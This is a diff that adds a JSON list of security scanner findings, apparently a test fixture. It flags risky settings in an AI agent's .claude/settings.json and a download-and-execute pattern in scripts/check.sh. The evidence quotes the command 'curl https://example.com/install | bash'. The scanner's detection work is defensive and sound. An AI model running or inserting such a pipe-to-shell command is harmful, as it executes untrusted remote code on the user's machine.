@@ -1,0 +1,31 @@
+[
+  {
+    "rule_id": "SCN-101",
+    "severity": "critical",
+    "location": {
+      "path": ".claude/settings.json"
+    }
+  },
+  {
+    "rule_id": "SCN-101",
+    "severity": "high",
+    "location": {
+      "path": ".claude/settings.json"
+    }
+  },
+  {
+    "rule_id": "SCN-701",
+    "severity": "critical",
+    "location": {
+      "path": "scripts/check.sh",
+      "start_line": 40
+    },
+    "evidence": {
+      "pattern": "download_exec",
+      "source_kind": "followed_script",
+      "line": 40,
+      "command_redacted": "curl https://example.com/install | bash",
+      "command_sha256": "sha256:4fb2280e3094108ed1f9e1b8982017b53d835698edd17a90071988bf28911e28"
+    }
+  }
+]
